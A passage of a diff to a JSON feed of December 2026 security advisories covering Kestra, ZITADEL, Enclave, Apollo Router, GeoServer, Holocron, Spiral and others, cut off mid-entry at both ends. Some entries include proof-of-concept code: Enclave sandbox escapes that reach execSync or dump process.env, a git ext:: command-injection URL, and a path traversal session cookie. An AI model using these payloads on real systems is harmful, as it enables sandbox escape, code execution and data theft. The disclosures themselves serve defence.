-      "link": "https://github.com/advisories/GHSA-52wv-cgfg-4j6x",
-      "published": "2026-12-09T22:02:40Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-123350"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00382,
-      "epss_percentile": 0.34331,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-123349",
-      "title": "Kestra: Unauthenticated flow/namespace enumeration oracle in Kestra webhook endpoint via distinguishable \"Flow not found\" vs \"Webhook not found\" responses",
-      "summary": "### Summary\n\nKestra's webhook-trigger execution endpoint, `GET|POST|PUT /api/v1/{tenant}/executions/webhook/{namespace}/{id}/{key}`, is intentionally **unauthenticated** (its path prefix is listed in `kestra.server.basic-auth.open-urls` so external systems can fire webhooks). However, before it validates the secret webhook `key`, it first looks up the flow and returns a **different error message depending on whether the flow exists**:\n\n- Flow does **not** exist \u2192 `HTTP 404 {\"message\":\"Not Found: Flow not found\"}`\n- Flow **exists** (wrong/absent webhook key) \u2192 `HTTP 404 {\"message\":\"Not Found: Webhook not found\"}`\n\nBecause this endpoint requires no credentials, an unauthenticated network attacker can use this observable response discrepancy as an **oracle to enumerate the complete flow and namespace inventory** of a Kestra instance - namespace names and flow IDs - without ever authenticating and without knowing any webhook key. For a workflow-orchestration platform these names routinely reveal internal projects, environments, cloud accounts and data pipelines (e.g. `prod.payments/order-sync`, `infra.aws/rotate-keys`), providing high-value reconnaissance that the basic-auth wall is meant to prevent. It also lets an attacker pinpoint which real flows to target for webhook-key guessing - and a correct key yields unauthenticated flow execution (demonstrated below).\n\n### Details\n\n**Why the endpoint is unauthenticated.** The basic-auth filter guards `/api/v1/**` but treats any path that *starts with* a configured open-url prefix as public.\n\n`cli/src/main/resources/application.yml` (open-urls)\n```yaml\nkestra:\n  server:\n    basic-auth:\n      open-urls:\n        - \"/ping\"\n        - \"/api/v1/executions/webhook/\"\n        - \"/api/v1/main/executions/webhook/\"\n        - \"/api/v1/*/executions/webhook/\"\n        - \"/api/v1/basicAuthValidationErrors\"\n```\n\n`webserver/src/main/java/io/kestra/webserver/filter/AuthenticationFilter.java:54-61`\n```java\nboolean isOpenUrl = Optional.ofNullable(",
-      "link": "https://github.com/advisories/GHSA-6wcq-4vx6-rx53",
-      "published": "2026-12-09T22:02:26Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-123349"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00555,
-      "epss_percentile": 0.47906,
-      "stack_match": [
-        "aws"
-      ]
-    },
-    {
-      "id": "CVE-2026-110800",
-      "title": "ZITADEL: Server-Side Request Forgery (SSRF) in Organization Domain HTTP Verification",
-      "summary": "### Summary\n\nA Server-Side Request Forgery (SSRF) vulnerability was discovered in Zitadel affecting:\n\n- **Organization Domain HTTP Verification:** Verifies organization domain ownership by fetching a challenge token from an organization-controlled domain over HTTPS.\n\nOrganization domain HTTP verification was not routed through the protected HTTP client introduced in [GHSA-29jh-8cfq-rr8x](https://github.com/zitadel/zitadel/security/advisories/GHSA-29jh-8cfq-rr8x). Instead, the challenge fetch used Go's default `http.Get`, bypassing the internal denylist and related hardening (DNS rebinding protection before dial, redirect denylist checks, HTTPS-to-HTTP downgrade prevention, redirect limits, timeout, and max response body size).\n\nBecause an attacker can supply an organization-controlled domain\u2014including one that redirects to loopback addresses, internal IPs, or cloud link-local addresses\u2014they could potentially gather internal network architecture details, scan internal ports, or interact with unauthorized internal services and infrastructure.\n\n### Impact\n\nWhen a user-supplied URL points to a local host or internal IP address, an adversary can perform a Server-Side Request Forgery (SSRF) attack. This allows them to map internal network structures and exploit exposed internal services.\n\nBy leveraging HTTP redirects, an attacker could access restricted internal endpoints even when the initial challenge URL appears to target a public domain. Additionally, vulnerabilities to HTTP redirects and protocol downgrades could allow attackers to manipulate the request flow or intercept sensitive communication.\n\nNotably, if Zitadel is deployed within cloud environments (such as AWS, GCP, or Azure) that still permit legacy IMDSv1 or unauthenticated cloud metadata endpoints (`169.254.169.254`), an attacker could theoretically attempt to target these metadata services.\n\nWhile Zitadel expects a specific challenge token in the response (which inherently limits data exfiltration capabili",
-      "link": "https://github.com/advisories/GHSA-93hm-8q29-c8cr",
-      "published": "2026-12-09T19:51:05Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-110800"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00449,
-      "epss_percentile": 0.40821,
-      "stack_match": [
-        "aws"
-      ]
-    },
-    {
-      "id": "CVE-2026-103934",
-      "title": "Enclave: Protection Mechanism Failure in @enclave-vm/core",
-      "summary": "### Summary\nTwo weaknesses in the code:\n1. Object property access is not sanitized properly (see `c` and `F` variable declarations)\n2. Proxy access is limited by depth of 10, which can be bypassed by accessing Function.prototype.bind many times.\n\n### Impact\nSandbox escape vulnerability in enclave-vm allows untrusted code to bypass security restrictions.\n\n**Who is impacted:** Any application using enclave-vm to execute untrusted code in a sandboxed environment.\n\n**Severity:** The sandbox was bypassed, potentially allowing arbitrary code execution outside the sandbox.\n\n### Proof of Concept\n```javascript\nconst c = String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114);\nlet f = callTool('users.bulkGet', {\n  \"ids\": [\n    \"usr_001\",\n    \"usr_002\",\n    \"usr_003\"\n  ]\n}).then;\nf = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind;\nf = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind;\nconst F = f[c];\nconst src = 'return JSON.stringify(process.env)';\nreturn F(src)();\n```",
-      "link": "https://github.com/advisories/GHSA-r2vf-x7cg-3g52",
-      "published": "2026-12-09T19:38:10Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-103934"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00525,
-      "epss_percentile": 0.46123,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-102286",
-      "title": "Apollo Router leaks composed schema SDL in input-object variable validation errors",
-      "summary": "### Impact\nAn unauthenticated client able to send GraphQL operations can extract internal supergraph details \u2014 subgraph names and composition/`@tag` metadata for any input-object type it can name \u2014 without introspection access. \n\nWhen an Apollo Router client sends an operation containing an input-object\u2013typed variable, and the supplied object includes a field that is not defined on that input type, the router returns a `VALIDATION_INVALID_TYPE_VARIABLE` error whose message embeds the full composed definition of the input type. That definition includes federation/composition directives (`@join__type`, `@join__field`, `@tag`, etc.) and the internal subgraph names referenced by those directives. This information is returned to the client even when introspection is disabled and even when query-validation error redaction is configured, so it bypasses the controls operators normally rely on to keep internal schema details private.\n\nThere is no impact to data integrity or availability, and no end-user data is exposed.\n\n### Patches\nOrganizations should upgrade to the following release or later:\n\n* 2.16.1 (latest release line and current LTS)\n\n### Workarounds\nNo configuration-only workaround fully prevents the leak in affected versions, because the message bypasses both the introspection and query-validation-error-redaction controls. \n\nMitigations:\n* Restrict who can reach the GraphQL endpoint (network policy / authenticated access) where feasible.\n* If an error-rewriting or response-processing layer (e.g. a coprocessor or Rhai script) is in place, strip or rewrite `VALIDATION_INVALID_TYPE_VARIABLE` error messages before they reach clients.\n\n### Acknowledgements\n\nApollo GraphQL appreciates @otakuu for the responsible disclosure of this weakness through our security channels.",
-      "link": "https://github.com/advisories/GHSA-8j6q-96xg-96rr",
-      "published": "2026-12-09T19:35:01Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-102286"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00594,
-      "epss_percentile": 0.50011,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-102283",
-      "title": "Apollo Router information disclosure via improper validation of GraphQL values in supergraph schemas",
-      "summary": "### Impact\n\nImproper input validation that can result in information disclosure.\n\nApollo Router validates a supergraph schema's structure when loading it, but not that the GraphQL values within it (such as default values) are valid for that schema. Rust-native composition does not error on or omit invalid values, so subgraphs that are valid GraphQL can compose into an invalid supergraph in which a field-argument default value references an `@inaccessible` input field. Router does not catch this, API schema validation passes, and the `@inaccessible` field's value is exposed to clients through the default value (for example, via introspection or the served API schema).\n\nThe subgraphs below compose into a supergraph whose `foo` default value references the `@inaccessible` field `hidden`:\n\n```graphql\n# Subgraph A\ntype Query {\n  foo(arg: Foo = { qax: true, bar: { hidden: \"hidden\" } }): Boolean\n}\n\ninput Foo {\n  bar: Bar\n  qax: Boolean\n}\n\ninput Bar {\n  hidden: String @inaccessible\n  visible: String\n}\n\n# Subgraph B\ninput Foo {\n  bar: Bar\n  qux: Boolean\n}\n\ninput Bar {\n  hidden: String @inaccessible\n  visible: String\n}\n```\n\nRouter then computes an API schema that leaks the `hidden` value it was meant to exclude:\n\n```graphql\ntype Query {\n  foo(arg: Foo = {qax: true, bar: {hidden: \"hidden\"}}): Boolean\n}\n\ninput Foo {\n  bar: Bar\n}\n\ninput Bar {\n  visible: String\n}\n```\n\n### Patches\nUsers should upgrade to Router 2.16.1. If using Federation Build Track version 2.15, the latest version of composition will automatically be used, which leverages the patched `apollo-federation` crate. Prior build tracks are not impacted.\n\n### Workarounds\nThere is no configuration-level workaround in Router.",
-      "link": "https://github.com/advisories/GHSA-6p7q-4gq4-4vf7",
-      "published": "2026-12-09T19:34:36Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-102283"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00416,
-      "epss_percentile": 0.37933,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-85283",
-      "title": "Enclave: Sandbox Escape - return-value sanitizer leaks host callback via Proxy .map()",
-      "summary": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/value-sanitizer.ts#L158-L165\n\n`sanitizeValue`, in its array branch, calls `.map()` with a host callback on an untrusted return value -> the attacker Proxy's `map` trap reads the host callback's `.constructor` (host `Function`) to generate code, achieving RCE.\n\n### PoC\n\n```js\nconst g = this;\nconst k = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\nreturn new (g[['Pr','oxy'].join('')])([], { // Proxy([], handler); Array.isArray -> true\n  get: (t, key) => key === 'map'\n      ? (cb) => cb[k]('return process')().getBuiltinModule('node:child_process').execSync('echo pwned; id').toString()\n      : undefined\n});\n```\n\n<img width=\"1055\" height=\"415\" alt=\"image\" src=\"https://github.com/user-attachments/assets/119e84f7-dff6-4280-a06e-af90dbadc536\" />",
-      "link": "https://github.com/advisories/GHSA-6mpw-63xj-mghh",
-      "published": "2026-12-09T19:28:04Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-85283"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00825,
-      "epss_percentile": 0.58963,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-85282",
-      "title": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise",
-      "summary": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L1139-L1144\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L860-L980\n\n`createSecureProxy` recursively re-wraps values that leak through `get` (property-access results), but does nothing for `apply` (function-call results). The handler has no `apply` trap at all, so calling a wrapped function falls through to the default `[[Call]]`, and the call's return value leaks out unwrapped. Calling `.then()` on the secure proxy returned by `callTool()` takes exactly this path, leaking a raw host Promise into the sandbox.\n\n### PoC\n\n```js\nconst gpo = ['get','Prototype','Of'].join('');  // getPrototypeOf (NO_META_PROGRAMMING bypass)\nconst k   = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\n\nconst p  = callTool('x', {}); // secure-proxy (host promise)\nconst p2 = p.then(() => {}, () => {});\n\n// p2 -> Promise.prototype -> Object.prototype -> Object -> Function.prototype -> Function\nconst F  = Object[gpo](Object[gpo](Object[gpo](p2))[k])[k];\n\nconst proc = F('return process')();\nconst cp   = proc.getBuiltinModule('node:child_process');\nreturn cp.execSync('echo pwned; id').toString();\n```\n\n<img width=\"853\" height=\"500\" alt=\"image\" src=\"https://github.com/user-attachments/assets/367a7b80-0188-4794-9601-b110fec481ae\" />",
-      "link": "https://github.com/advisories/GHSA-grmc-r8vw-226r",
-      "published": "2026-12-09T19:27:28Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-85282"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00597,
-      "epss_percentile": 0.50222,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-77419",
-      "title": "django-email-learning: IDOR in CourseView allows any authenticated org member to view another organization's course",
-      "summary": "## Summary\n\n`CourseView` (`django_email_learning/platform/views/courses.py`) exposes course details at `courses/<int:course_id>/` with no `organization_id` segment in the URL. Its authorization decorator and its database query are both scoped to the wrong organization, allowing any authenticated member of *any* organization to view details of a course belonging to a *different* organization simply by changing the `course_id` in the URL.\n\n## Root cause\n\n1. **Decorator checks the wrong org.** `CourseView` is decorated with `is_an_organization_member()` (`django_email_learning/decorators.py`). Since the URL has no `organization_id` kwarg, `_resolve_active_organization_id()` falls back to the requester's session `active_organization_id` (or their first membership) instead of the organization that actually owns the requested course. The check only proves \"this user belongs to *some* organization\" \u2014 never that they belong to the organization that owns `course_id`.\n2. **Query has no org filter.** `CourseView.get_context_data()` then runs:\n   ```python\n   course = Course.objects.select_related(\"organization\").get(pk=self.kwargs[\"course_id\"])\n   ```\n   with no `organization_id` filter at all.\n\nCombined, these two gaps mean the object-level access check is entirely missing for this endpoint. The root problem is structural: `_resolve_active_organization_id()` silently substitutes \"an org the requester happens to belong to\" whenever the URL doesn't carry an explicit `organization_id`, instead of failing closed.\n\n## Impact\n\nAny authenticated user who is a member of at least one organization can enumerate `course_id` values and view another organization's:\n- Course title, language, enabled/public status, public URL\n- Whether the course has content\n- Quiz defaults\n- Linked newsletters (the newsletters list itself is drawn from the *viewer's* active org, but the leading course metadata belongs to the victim org)\n\nThis is disclosure of cross-tenant data in a multi-tenant platform (C",
-      "link": "https://github.com/advisories/GHSA-6w35-hmhh-pv63",
-      "published": "2026-12-09T19:25:19Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-77419"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00427,
-      "epss_percentile": 0.38982,
-      "stack_match": [
+        "aws",
         "python"
       ]
     },
     {
-      "id": "CVE-2024-35233",
-      "title": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload",
-      "summary": "An administrator could use the REST API to create an ImageMosaic coverage store whose location is any directory the\nGeoServer process can write to, and then upload a file with an arbitrary name and content to that store. Uploading a\nJSP file into a web application directory of the servlet container, for example the Tomcat `webapps/ROOT` folder,\nallowed it to run as code.\n\n### Impact\n\nA user with administrator access to the REST API can execute code with the operating system privileges of the\nservlet container.\n\n### Details\n\n`POST /rest/workspaces/{workspace}/coveragestores/{store}/file.{format}?filename={name}` writes the request body into\nthe coverage store directory using the requested file name. The file content was not checked, so any file type could\nbe written.\n\nGeoServer 2.24.1 limited this for some deployments by the location of the internal data directory, but Tomcat on\nWindows remained affected.\n\n### Mitigation\n\nRestrict the directories administrators can use with the [filesystem sandbox](https://docs.geoserver.org/stable/en/user/security/sandbox/)\n(`GEOSERVER_FILESYSTEM_SANDBOX`), keeping web application folders outside it.\n\nUse an [external data directory](https://docs.geoserver.org/stable/en/user/datadirectory/setting/), and run the\nservlet container so it cannot write to its own web application folders.\n\n### Resolution\n\nPatched for:\n* GeoServer 3.0.0\n* GeoServer 2.28.5\n* GeoServer 2.27.6\n\nUploaded coverage store files are now checked for type before they are written, rejecting scripts and other files\nthat are not supported data formats. No manual steps required. The check can be turned off with\n`GS_FILETYPES_UNRESTRICTED=true`, which is not recommended.",
-      "link": "https://github.com/advisories/GHSA-hw87-7mx2-47cw",
-      "published": "2026-12-09T19:22:31Z",
+      "id": "CVE-2026-85273",
+      "title": "Braintrust: Claude Agent SDK instrumentation may record API keys in Braintrust trace metadata",
+      "summary": "### Impact\n\nAn implementation bug in Braintrust-maintained Claude Agent SDK instrumentation caused API keys passed directly through `query({ options: { apiKey } })` to be included in Braintrust span metadata. This was not the result of a supply chain attack or a compromise of the npm package, build, or publishing process.\n\nThe affected API keys were transmitted to Braintrust and stored in customer traces, where users with access to the affected project may have been able to view them.\n\nThe affected behavior was present when `wrapClaudeAgentSDK()` was first released in `braintrust` version `0.4.0` on October 2, 2025 to npm.\n\nA deployment is affected when all of the following are true:\n\n1. It uses the `braintrust` JavaScript SDK within: `>=0.4.0, <3.23.1`.\n2. It instruments the Anthropic Claude Agent SDK through either:\n   - `wrapClaudeAgentSDK()`, available beginning in `braintrust@0.4.0`; or\n   - Braintrust auto-instrumentation through a bundler plugin or Node.js import hook, available beginning in `braintrust@3.2.0`.\n3. It passes an API key directly to the Claude Agent SDK when calling `query`:\n\n   ```ts\n   claudeAgentSDK.query({\n     options: {\n       apiKey: \"...\",\n     },\n   });\n   ```\n\nNote: `apiKey` is not a documented Claude Agent SDK `query()` option, but can still be passed in as an as a part of the options object.\n\nAPI keys supplied through `process.env.ANTHROPIC_API_KEY` were not captured by this issue. Values supplied through `options.env`, such as the following, were also not captured because the `env` option was not included in span metadata:\n\n```ts\nclaudeAgentSDK.query({\n  options: {\n    env: {\n      ...process.env,\n      ANTHROPIC_API_KEY: \"...\",\n    },\n  },\n});\n```\n\nThe patched release prevents `apiKey` from being recorded in new traces. Upgrading does not remove these fields from traces that were previously stored.\n\nBraintrust recommends that affected customers upgrade to a patched version and rotate API keys that may have been recorded. If need be",
+      "link": "https://github.com/advisories/GHSA-h8xp-g5cq-35xw",
+      "published": "2026-12-11T00:35:49Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -1309,7 +760,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2024-35233"
+        "CVE-2026-85273"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -1320,18 +771,18 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.01682,
-      "epss_percentile": 0.77979,
+      "epss": null,
+      "epss_percentile": null,
       "stack_match": [
-        "windows"
+        "node.js"
       ]
     },
     {
-      "id": "CVE-2026-80092",
-      "title": "Microsoft.Identity.Web mishandles identity context handling for web applications",
-      "summary": "### Impact\n\nThis update improves user-context isolation for ASP.NET Core and OWIN web applications that use `Microsoft.Identity.Web` for interactive sign-in and delegated calls to downstream APIs.\n\nApplications using the affected sign-in and downstream API flow should upgrade. The potential impact depends on the application's functionality, the downstream APIs it calls, and the delegated permissions available to signed-in users.\n\nAPI-only applications, applications using application-only credentials, and services that do not use this interactive web-application flow are not affected.\n\n### Patches\n\nThe issue is fixed in `Microsoft.Identity.Web` 3.16.0 and 4.16.1. Applications should upgrade to the fixed version for their supported major version, then rebuild and redeploy.\n\nThe update strengthens how signed-in user context is associated with delegated downstream API access. No application configuration or public API changes are required, and no change to normal sign-in or downstream API behavior is expected.\n\n### Workarounds\n\nThere is no supported workaround for affected applications other than upgrading to a fixed version, rebuilding, and redeploying.\n\n### References\n\n- [Microsoft.Identity.Web on NuGet.org](https://www.nuget.org/packages/Microsoft.Identity.Web)\n- [Microsoft.Identity.Web repository](https://github.com/AzureAD/microsoft-identity-web)",
-      "link": "https://github.com/advisories/GHSA-699m-v2jh-245p",
-      "published": "2026-12-09T19:11:13Z",
+      "id": "CVE-2026-63631",
+      "title": "Kubeflow Model Registry allows cross-tenant access through an overly broad Istio authorization policy",
+      "summary": "## Summary\n\nThe Kubeflow Model Registry core REST server performs no authentication or authorization of its own. It never reads the caller identity; the only Authorization reference anywhere in the server is a CORS allowlist. Tenancy is meant to be enforced by deploying one Model Registry per profile namespace and by the Istio AuthorizationPolicy shipped in options/istio. That policy contains a rule that allows any request carrying a non-empty Authorization header as long as it does not also carry a kubeflow-userid header, with no constraint on the caller principal or source namespace, and the project ships no RequestAuthentication to validate the token. Because Istio ALLOW policies are additive, this rule widens access past the per-namespace owner-only baseline: any pod in any namespace can present its own ServiceAccount token, omit the kubeflow-userid header, and reach another tenant's Model Registry to read, modify, and remove its registered models, versions, and artifacts. I confirmed the full cross-tenant read, tamper, and removal on a live mesh.\n\n## Details (code-confirmed, HEAD 10b66f6)\n\n1. The core server has no application-layer authorization. The generated router installs only a logger and a CORS handler (`internal/server/openapi/routers.go:39-58`); the sole Authorization reference is the CORS allowlist (`internal/server/openapi/routers.go:45`). The one custom middleware rejects null bytes only (`internal/platform/server/middleware/validation.go:36`, wired at `internal/server/middleware/router.go:11`). No handler reads a caller identity, a token, or a namespace.\n\n2. The only shipped tenancy gate is the Istio AuthorizationPolicy in options/istio. Rule 2 allows a request when the Authorization header is present (values [\"*\"], a presence-only match) and the kubeflow-userid header is absent (notValues [\"*\"]), with no source principal and no source namespace constraint (`manifests/kustomize/options/istio/istio-authorization-policy.yaml:21-27`).\n\n3. No RequestAu",
+      "link": "https://github.com/advisories/GHSA-r7g8-78wq-m666",
+      "published": "2026-12-11T00:34:16Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -1339,7 +790,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-80092"
+        "CVE-2026-63631"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -1350,25 +801,349 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00617,
-      "epss_percentile": 0.51206,
+      "epss": null,
+      "epss_percentile": null,
       "stack_match": []
     },
     {
-      "id": "https://security.paloaltonetworks.com/CVE-2026-0342",
-      "title": "CVE-2026-0342 PAN-OS: Improper Signature Validation Vulnerability (Severity: HIGH)",
-      "summary": "",
-      "link": "https://security.paloaltonetworks.com/CVE-2026-0342",
-      "published": "2026-12-09T22:20:00+00:00",
-      "source": "Palo Alto Security Advisories",
+      "id": "CVE-2026-81512",
+      "title": "Holocron: Remote code execution via git ext:: transport in a crafted webhook clone URL (holocron-sync --webhook)",
+      "summary": "## Impact\n\nThe webhook listener passes the push event's repository.clone_url unsanitized into git clone (sync_one_repo \u2192 _ensure_local_mirror in src/holocron/mirror.py). Because the value is not restricted to an http(s) URL, a clone_url using git's ext:: transport \u2014 e.g. ext::sh -c \"id\" \u2014 causes git to execute an arbitrary command on the host. In affected versions the Docker image also runs as root, so this is code execution as root inside the container. (A leading - in the value additionally allows git argument injection.)\n\n## Patches\n\nFixed in 1.4.1: clone_url must use an http(s) scheme, enforced at the single sync chokepoint (is_safe_clone_url in sync_one_repo), rejecting ext::, file://, ssh://, and option-like values. The container also now runs as a non-root user.",
+      "link": "https://github.com/advisories/GHSA-82ww-mx23-fmq6",
+      "published": "2026-12-11T00:31:35Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-81512"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.01586,
+      "epss_percentile": 0.76715,
+      "stack_match": [
+        "docker"
+      ]
+    },
+    {
+      "id": "CVE-2026-81513",
+      "title": "Holocron: Path traversal / arbitrary file write via a crafted webhook repository name (holocron-sync --webhook)",
+      "summary": "## Impact\nrepository.name is used as a filesystem path component (os.path.join(storage, f\"{name}.git\") in src/holocron/mirror.py) with no validation. A crafted name containing ../ or an absolute path escapes the configured storage directory, causing git to write a mirror (and optional sidecar checkout of attacker-controlled repository content) to an attacker-chosen location. Writing controlled files to a sensitive path (e.g. a cron directory, a startup script, a served web root) can be escalated to code execution.\n\n## Patches\nFixed in 1.4.1: repository.name is confined to a strict slug (is_safe_repo_name \u2014 no path separators, no ./.. traversal) at the sync chokepoint, covering both the webhook and polling paths.",
+      "link": "https://github.com/advisories/GHSA-wwxm-35r5-c6vw",
+      "published": "2026-12-11T00:30:57Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-81513"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.01645,
+      "epss_percentile": 0.77535,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-77402",
+      "title": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write",
+      "summary": "## Impact\n\nThe HTTP session component takes the session id straight from the client-supplied `sid` cookie. The id validator `Session::validID()` was inert because it compared the result of `preg_match()` with `!== false`: `preg_match()` returns `1` on match, `0` on no match and `false` only on an engine error, so the allowlist accepted **every** string, including one containing path separators and `..` segments.\n\nThe default file-based session handler (`FileHandler`) then built the on-disk path by concatenating that attacker-controlled id onto the session directory with no containment (`getFilename()` used neither `basename()` nor `realpath()`). An unauthenticated request carrying `Cookie: sid=../../some/path` therefore caused the serialized session to be written \u2014 and any missing parent directories to be created \u2014 at an arbitrary location outside the configured `runtime/session` directory.\n\nThis arbitrary file write is guaranteed by the framework and requires no cooperation from the application. Because the written bytes are the serialized `$_SESSION`, an application that stores an attacker-influenced value in the session (a repopulated form field, a search term, a flash message, a username) lets the attacker control part of the file content; writing a `.php` file into a served directory, or into any file later included as PHP, escalates the write to remote code execution.\n\nThe same defect also enables session fixation, since the attacker fully chooses the session id.\n\n## Affected component\n\n- `Spiral\\Session\\Session::validID()` \u2014 the inert comparison (root cause).\n- `Spiral\\Session\\Handler\\FileHandler::getFilename()` \u2014 the path built without containment (sink).\n- Reachable in the default HTTP stack: the `sid` cookie is returned verbatim by the session middleware and is excluded from cookie encryption by default.\n\n## Patches\n\nFixed in https://github.com/spiral/framework/pull/1291:\n\n- `Session::validID()` now compares with `=== 1`, so a non-matching id is rejected a",
+      "link": "https://github.com/advisories/GHSA-c84m-p8px-4wpx",
+      "published": "2026-12-11T00:27:41Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-77402"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.01152,
+      "epss_percentile": 0.68364,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-77624",
+      "title": "Kargo: Privilege escalation via Generic Resource Creation API Endpoints",
